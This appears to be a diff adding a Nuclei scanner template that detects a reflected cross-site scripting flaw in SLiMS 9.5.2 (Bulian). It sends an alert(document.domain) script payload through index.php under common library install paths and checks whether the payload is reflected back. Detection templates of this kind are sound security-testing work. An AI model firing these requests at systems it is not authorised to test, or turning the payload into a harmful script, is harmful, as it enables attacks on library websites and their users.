@@ -1,0 +1,43 @@
+id: slims-9-xss-index
+name: Senayan Library Management System v9.5.2 (Bulian) - Cross-Site Scripting
+author: nblirwn
+severity: medium
+description: SLiMS 9.5.2 (Bulian) vulnerable to Cross-Site Scripting in index.php. When injected, website will execute the payload repeatedly
+tags:
+- senayan
+- xss
+- slims
+- vuln
+- nuclei
+references:
+- https://github.com/slims/slims9_bulian/issues/185
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /index.php/%22--%3E<script>alert(document.domain)</script>/index.php
+  - /perpustakaan/index.php/%22--%3E<script>alert(document.domain)</script>/index.php
+  - /slims/index.php/%22--%3E<script>alert(document.domain)</script>/index.php
+  - /perpustakaan/slims/index.php/%22--%3E<script>alert(document.domain)</script>/index.php
+  - /e-library/index.php/%22--%3E<script>alert(document.domain)</script>/index.php
+  - /perpus/index.php/%22--%3E<script>alert(document.domain)</script>/index.php
+  - /digilib/index.php/%22--%3E<script>alert(document.domain)</script>/index.php
+  - /bulian/index.php/%22--%3E<script>alert(document.domain)</script>/index.php
+  - /library/index.php/%22--%3E<script>alert(document.domain)</script>/index.php
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - <script>alert(document.domain)</script>
+    - SLiMS
+    - name="author
+  - type: dsl
+    dsl:
+    - contains(content_type, "text/html")
+  - type: status
+    status:
+    - 200
